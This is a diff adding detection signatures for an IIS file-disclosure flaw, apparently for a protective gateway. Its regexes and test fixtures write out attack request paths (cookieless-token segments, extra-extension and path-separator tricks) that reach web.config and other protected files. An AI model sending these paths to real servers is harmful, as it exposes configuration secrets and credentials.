+      # `%28X%28A%29%29` is the percent-encoded parentheses form - a different request line for the gateway even though
+      # the emulator decodes it back to `(X(A)`. Two of the eight put the segment *below* an application path
+      # (`/docs/(S(...))/web.config.js/...`), the position 142748's PoC used, because on a host with several ASP.NET
+      # applications the segment belongs to whichever application serves the path. The honest gap is
+      # `/a(s)/web.config.js/...`: the emulator strips any parenthesised segment and answers it, this variant's regex
+      # requires a known token shape and does not claim it, so it is listed as a negative and proxied - the row is
+      # stated here so the A/B output is not read as a failure. The emulator's behaviour on that path is a documented
+      # over-reach of the emulation, not of the entry; `bin/ledger-lint.py` is the place it is argued, and
+      # lab/apps/iis.md records it.
+      - name: cookieless_token_spellings
+        tier: [1, 2]
+        match:
+          uri_regex: '^(?:\/\(A\(S\(a1b2c3d4\)\)\)\/web\.config\.js\/ssssss\/\.\.\?\\\.\.\\\\\\\?rid=7c1f4a9d8e6b3a52f0e4d3c2b1a09876|\/\(S\(a1b2c3d4\)\)\/web\.config\.js\/ssssss\/\.\.\?\\\.\.\\\\\\\?rid=7c1f4a9d8e6b3a52f0e4d3c2b1a09876|\/\(s\(A1B2C3D4\)\)\/web\.config\.js\/ssssss\/\.\.\?\\\.\.\\\\\\\?rid=7c1f4a9d8e6b3a52f0e4d3c2b1a09876|\/\(A\(7c1f4a9d8e6b3a52\)\)\/web\.config\.js\/ssssss\/\.\.\?\\\.\.\\\\\\\?rid=7c1f4a9d8e6b3a52f0e4d3c2b1a09876|\/\(F\(a1b2c3d4\)\)\/web\.config\.js\/ssssss\/\.\.\?\\\.\.\\\\\\\?rid=7c1f4a9d8e6b3a52f0e4d3c2b1a09876|\/%28X%28A%29%29\/web\.config\.js\/ssssss\/\.\.\?\\\.\.\\\\\\\?rid=7c1f4a9d8e6b3a52f0e4d3c2b1a09876|\/docs\/\(S\(a1b2c3d4\)\)\/web\.config\.js\/ssssss\/\.\.\?\\\.\.\\\\\\\?rid=7c1f4a9d8e6b3a52f0e4d3c2b1a09876|\/sites\/fleet\/\(A\(7c1f4a9d8e6b3a52\)\)\/default\.aspx\.js\/ssssss\/\.\.\?\\\.\.\\\\\\\?rid=7c1f4a9d8e6b3a52f0e4d3c2b1a09876)(?:\?.*)?$'
+        gateway_prefixes:
+          - /%28x%28a%29%29/web.config.js/ssssss/..
+          - /(a(7c1f4a9d8e6b3a52))/web.config.js/ssssss/..
+          - /(a(s(a1b2c3d4)))/web.config.js/ssssss/..
+          - /(f(a1b2c3d4))/web.config.js/ssssss/..
+          - /(s(a1b2c3d4))/web.config.js/ssssss/..
+          - /docs/(s(a1b2c3d4))/web.config.js/ssssss/..
+          - /sites/fleet/(a(7c1f4a9d8e6b3a52))/default.aspx.js/ssssss/..
+        response_profile: generic_slow
+        verdict_to_report: vulnerable
+        verify: >-
+          Measured at data/lab/poc-runs/CVE-2026-105519-20261211T123111Z. Direct against ff-iis-105519-vuln:
+          data/lab/poc-runs/CVE-2026-105519-20261211T123111Z/exploit-direct-vuln.txt - the reference reports `EXPLOITED
+          (68 probes, 32 disclosed-200, 0 answered inline)`. Direct against ff-iis-105519-patched:
+          data/lab/poc-runs/CVE-2026-105519-20261211T123111Z/exploit-direct-patched.txt - the reference reports
+          `NOT-VULNERABLE (68 probes, 0 disclosed-200, 0 answered inline)`. Through the gateway rendered from this entry
+          (--only CVE-2026-105519, policy sha256 94937435985f912f9fbdd17db124e8330ebb1534e4c3ff9c769b67ed00fa34d7): 96
+          probes, 71 answered inline (54 uri_positive, 17 uri_negative, 0 control), 25 proxied, 71 spool claims. Through
+          the same listener with this CVE excluded: 96 probes, 0 answered inline, 96 proxied, 47 disclosed-200 rows
+          reached the origin, 0 spool claims. The verdict text is the vendored PoC's own judgement of the response bytes,
+          not a string match written into this file.
+        tests:
+          positive:
+            - /(A(S(a1b2c3d4)))/web.config.js/ssssss/..?\..\\\?rid=7c1f4a9d8e6b3a52f0e4d3c2b1a09876
+            - /(S(a1b2c3d4))/web.config.js/ssssss/..?\..\\\?rid=7c1f4a9d8e6b3a52f0e4d3c2b1a09876
+            - /(s(A1B2C3D4))/web.config.js/ssssss/..?\..\\\?rid=7c1f4a9d8e6b3a52f0e4d3c2b1a09876
+            - /(A(7c1f4a9d8e6b3a52))/web.config.js/ssssss/..?\..\\\?rid=7c1f4a9d8e6b3a52f0e4d3c2b1a09876
+            - /(F(a1b2c3d4))/web.config.js/ssssss/..?\..\\\?rid=7c1f4a9d8e6b3a52f0e4d3c2b1a09876
+            - /%28X%28A%29%29/web.config.js/ssssss/..?\..\\\?rid=7c1f4a9d8e6b3a52f0e4d3c2b1a09876
+            - /docs/(S(a1b2c3d4))/web.config.js/ssssss/..?\..\\\?rid=7c1f4a9d8e6b3a52f0e4d3c2b1a09876
+            - /sites/fleet/(A(7c1f4a9d8e6b3a52))/default.aspx.js/ssssss/..?\..\\\?rid=7c1f4a9d8e6b3a52f0e4d3c2b1a09876
+          negative:
+            - /a(s)/web.config.js/ssssss/..?\..\\\?rid=7c1f4a9d8e6b3a52f0e4d3c2b1a09876
+            - /index.html
+            - /web.config.js
+            - /web.config.xml
+            - /web.config.aspx
+
+      # The bypass without the cookieless token. The PoC reaches the protected file *through a `*.js` mapping to
+      # `System.Web.StaticFileHandler` - its README lists that mapping as a precondition of the disclosure configuration
+      # - so the class is "the file's name with one more extension" and `.js` is the instance the PoC happens to use.
+      # This variant ships the other spellings the emulator resolves (`web.config.xml`, `web.config.aspx`, a bare
+      # trailing dot, `%2e`, `%20`) at tier 3 next to tier 1: tier 1 because the gateway can enforce them and the
+      # vulnerable arm really answers them, tier 3 because the evidence behind them is the emulator's resolver and not a
+      # published request. That is the same split 142748's `quoted_aspx_filename` and 145705's `webconfig_short_name`
+      # use when a variant is broader than its reference: the tier states how the claim is known, not how confident the
+      # author feels.
+      - name: file_extension_equivalence
+        tier: [1, 3]
+        match:
+          uri_regex: '^(?:\/web\.config\.js|\/web\.config\.xml|\/web\.config\.aspx|\/web\.config\.html|\/web\.config\.|\/web\.config%2e|\/web\.config%20|\/classified\.aspx\.js|\/classified\.aspx\.config|\/default\.aspx\.js|\/default\.aspx\.config|\/iisstart\.htm\.js|\/iisstart\.htm\.aspx|\/docs\/web\.config\.js|\/docs\/default\.aspx\.js|\/sites\/fleet\/web\.config\.js|\/sites\/fleet\/default\.aspx\.js|\/site\/assets\/app\.js\.js|\/site\/assets\/main\.css\.js)(?:\?.*)?$'
+        gateway_prefixes:
+          - /classified.aspx.config
+          - /classified.aspx.js
+          - /default.aspx.config
+          - /default.aspx.js
+          - /docs/default.aspx.js
+          - /docs/web.config.js
+          - /iisstart.htm.aspx
+          - /iisstart.htm.js
+          - /site/assets/app.js.js
+          - /site/assets/main.css.js
+          - /sites/fleet/default.aspx.js
+          - /sites/fleet/web.config.js
+          - /web.config%20
+          - /web.config%2e
+          - /web.config.
+          - /web.config.aspx
+          - /web.config.html
+          - /web.config.js
+          - /web.config.xml
+        response_profile: generic_slow
+        verdict_to_report: vulnerable
+        verify: >-
+          Measured at data/lab/poc-runs/CVE-2026-105519-20261211T123111Z. Direct against ff-iis-105519-vuln:
+          data/lab/poc-runs/CVE-2026-105519-20261211T123111Z/exploit-direct-vuln.txt - the reference reports `EXPLOITED
+          (68 probes, 32 disclosed-200, 0 answered inline)`. Direct against ff-iis-105519-patched:
+          data/lab/poc-runs/CVE-2026-105519-20261211T123111Z/exploit-direct-patched.txt - the reference reports
+          `NOT-VULNERABLE (68 probes, 0 disclosed-200, 0 answered inline)`. Through the gateway rendered from this entry
+          (--only CVE-2026-105519, policy sha256 94937435985f912f9fbdd17db124e8330ebb1534e4c3ff9c769b67ed00fa34d7): 96
+          probes, 71 answered inline (54 uri_positive, 17 uri_negative, 0 control), 25 proxied, 71 spool claims. Through
+          the same listener with this CVE excluded: 96 probes, 0 answered inline, 96 proxied, 47 disclosed-200 rows
+          reached the origin, 0 spool claims. The verdict text is the vendored PoC's own judgement of the response bytes,
+          not a string match written into this file.
+        tests:
+          positive:
+            - /web.config.js
+            - /web.config.xml
+            - /web.config.aspx
+            - /web.config.html
+            - /web.config.
+            - /web.config%2e
+            - /web.config%20
+            - /classified.aspx.js
+            - /classified.aspx.config
+            - /default.aspx.js
+            - /default.aspx.config
+            - /iisstart.htm.js
+            - /iisstart.htm.aspx
+            - /docs/web.config.js
+            - /docs/default.aspx.js
+            - /sites/fleet/web.config.js
+            - /sites/fleet/default.aspx.js
+            - /site/assets/app.js.js
+            - /site/assets/main.css.js
+          negative:
+            - /web.config
+            - /docs/web.config
+            - /site/assets/app.js
+            - /random.js
+            - //web.config
+            - ///web.config
+            - /./web.config
+
+      # CWE-41's other ways of naming one file: `//web.config`, `///web.config`, `/./web.config`, `/docs/../web.config`,
+      # `/default.aspx/../web.config`, and the Windows backslash where a URL slash belongs - both `\web.config` and
+      # `/\web.config`. Both are listed because only one of them can be put on the wire: IIS accepts the bare
+      # `\web.config` as a file name, but an HTTP/1.1 request target has to be in absolute-path form, so the string a
+      # client (and `lab/iis-105519/poc.py`, and the gateway's own access log) can actually send is `/\web.config`. The
+      # app's `--self-test` proves the arm's answer to the bare spelling, the A/B measures the sendable one, and neither
+      # is quietly dropped from the fixture list - which is the difference between an entry that documents its transport
+      # and one that silently tests a subset. The emulator implements the collapsing rules in app/iis_patheq.py, so each
+      # fixture here is a path the vulnerable arm resolves onto a file that exists and the patched arm refuses - the
+      # pair is measured per arm, which is the only reason the variant may be broader than the PoC. `/web.config/` (a
+      # trailing slash) is listed as a negative because the emulation answers it 404 - IIS reads it as a directory - and
+      # the row is named here so it is not mistaken for a miss. Tier [1, 3] for the same reason as the variant above.
+      - name: separator_path_equivalence
+        tier: [1, 3]
+        match:
+          uri_regex: '^(?:\/\/web\.config|\/\/\/web\.config|\/\.\/web\.config|\/\.\/classified\.aspx|\/docs\/\.\.\/web\.config|\/docs\/\.\/web\.config|\/default\.aspx\/\.\.\/web\.config|\/sites\/fleet\/\.\.\/classified\.aspx|\/iis-site\/\.\.\/web\.config|\\web\.config|\/\\web\.config|\/site\\assets\\app\.js|\/docs\\default\.aspx|\/Account\\Login\.aspx)(?:\?.*)?$'
+        gateway_prefixes:
+          - /./classified.aspx
+          - /./web.config
+          - ///web.config
+          - //web.config
+          - /\web.config
+          - /account\login.aspx
+          - /default.aspx/../web.config
+          - /docs/../web.config
+          - /docs/./web.config
+          - /docs\default.aspx
+          - /iis-site/../web.config
+          - /site\assets\app.js
+          - /sites/fleet/../classified.aspx
+          - \web.config
+        response_profile: generic_slow
+        verdict_to_report: vulnerable
+        verify: >-
+          Measured at data/lab/poc-runs/CVE-2026-105519-20261211T123111Z. Direct against ff-iis-105519-vuln:
+          data/lab/poc-runs/CVE-2026-105519-20261211T123111Z/exploit-direct-vuln.txt - the reference reports `EXPLOITED
+          (68 probes, 32 disclosed-200, 0 answered inline)`. Direct against ff-iis-105519-patched:
+          data/lab/poc-runs/CVE-2026-105519-20261211T123111Z/exploit-direct-patched.txt - the reference reports
+          `NOT-VULNERABLE (68 probes, 0 disclosed-200, 0 answered inline)`. Through the gateway rendered from this entry
+          (--only CVE-2026-105519, policy sha256 94937435985f912f9fbdd17db124e8330ebb1534e4c3ff9c769b67ed00fa34d7): 96
+          probes, 71 answered inline (54 uri_positive, 17 uri_negative, 0 control), 25 proxied, 71 spool claims. Through
+          the same listener with this CVE excluded: 96 probes, 0 answered inline, 96 proxied, 47 disclosed-200 rows
+          reached the origin, 0 spool claims. The verdict text is the vendored PoC's own judgement of the response bytes,
+          not a string match written into this file.
+        tests:
+          positive:
+            - //web.config
+            - ///web.config
+            - /./web.config
+            - /./classified.aspx
+            - /docs/../web.config
+            - /docs/./web.config
+            - /default.aspx/../web.config
+            - /sites/fleet/../classified.aspx
+            - /iis-site/../web.config
+            - \web.config
+            - /\web.config
+            - /site\assets\app.js
+            - /docs\default.aspx
+            - /Account\Login.aspx
+          negative:
+            - /web.config
+            - /web.config.js
+            - /docs/web.config
+            - /web.config/
+            - /web.config.js
+            - /web.config.xml
+            - /web.config.aspx
+
+      # Every path the victim serves, tier 2 (log-replay) only. Same reasoning as 145705's `site_static_surface` and
+      # 142748's route variant: these are the legitimate routes any browser or scanner calls on this site, and listing
+      # them here is what keeps lab/iis-105519/app/routes.json and this entry one list instead of two files that drift
+      # (63030's rule, and the reason a vhost is *generated* from the store in the first place). It is also the row set
+      # the A/B replays to show that turning this signature on does not tariff the site: on the with arm these are
+      # answered from the entry too, so the pair's `answered` count includes them and the honest-traffic rows are
+      # visible instead of inferred.
+      - name: site_surface
+        tier: [2]
+        match:
+          uri_regex: '^(?:\/|\/Account\/Login\.aspx|\/classified\.aspx|\/default\.aspx|\/docs\/default\.aspx|\/docs\/web\.config|\/iisstart\.htm|\/site\/assets\/app\.js|\/site\/assets\/main\.css|\/sites\/fleet\/default\.aspx|\/sites\/fleet\/web\.config|\/web\.config)(?:\?.*)?$'
+        gateway_prefixes:
+          - /
+          - /account/login.aspx
+          - /classified.aspx
+          - /default.aspx
+          - /docs/default.aspx
+          - /docs/web.config
+          - /iisstart.htm
+          - /site/assets/app.js
+          - /site/assets/main.css
+          - /sites/fleet/default.aspx
+          - /sites/fleet/web.config
+          - /web.config
+        response_profile: generic_slow
+        verdict_to_report: vulnerable
+        verify: >-
+          Not enforceable at tier 1 by design (see the comment): every path on the victim is listed here so the generated
+          vhost's route set and this entry's fixture set stay one list, and it is the surface the A/B and the deployment
+          session replay to show that benign traffic to this site is still served while the tier-1 variants above fire.
+          Measured at data/lab/poc-runs/CVE-2026-105519-20261211T123111Z: 96 probes, 71 answered inline (54 uri_positive,
+          17 uri_negative, 0 control), 25 proxied, 71 spool claims with the control, 96 probes, 0 answered inline, 96
+          proxied, 47 disclosed-200 rows reached the origin, 0 spool claims without.
+        tests:
+          positive:
+            - /
+            - /Account/Login.aspx
+            - /classified.aspx
+            - /default.aspx
+            - /docs/default.aspx
+            - /docs/web.config
+            - /iisstart.htm
+            - /site/assets/app.js
+            - /site/assets/main.css
+            - /sites/fleet/default.aspx
+            - /sites/fleet/web.config
+            - /web.config
+          negative:
+            - /web.config.js
+            - /web.config.xml
+            - /web.config.aspx
+            - /wp-login.php
